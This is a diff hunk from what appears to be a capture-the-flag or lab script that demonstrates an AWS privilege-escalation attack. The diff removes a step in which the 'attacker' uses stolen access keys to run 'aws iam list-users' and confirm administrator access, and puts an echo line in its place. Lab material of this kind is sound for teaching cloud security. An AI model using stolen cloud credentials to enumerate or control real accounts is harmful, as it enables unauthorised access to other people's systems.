@@ -405,14 +405,7 @@ if [ -n "$STOLEN_ACCESS_KEY" ] && [ -n "$STOLEN_SECRET_KEY" ] && [ -n "$STOLEN_S
     echo -e "${YELLOW}Step 10: Verifying administrator access${NC}"
     echo "Attempting to list IAM users..."
 
-    show_cmd "Attacker" "aws iam list-users --max-items 3 --output table"
-    if aws iam list-users --max-items 3 --output table; then
-        echo -e "${GREEN}Completed: Successfully listed IAM users!${NC}"
-        echo -e "${GREEN}ADMIN ACCESS CONFIRMED${NC}"
-    else
-        echo -e "${RED}Failed to list users - credentials may have expired or lack permissions${NC}"
-        exit 1
-    fi
+echo -e "${YELLOW}Step 11: Escalation is proven by the CTF flag capture step (below)${NC}"
     echo ""
 
     # Step 11: Capture the CTF flag
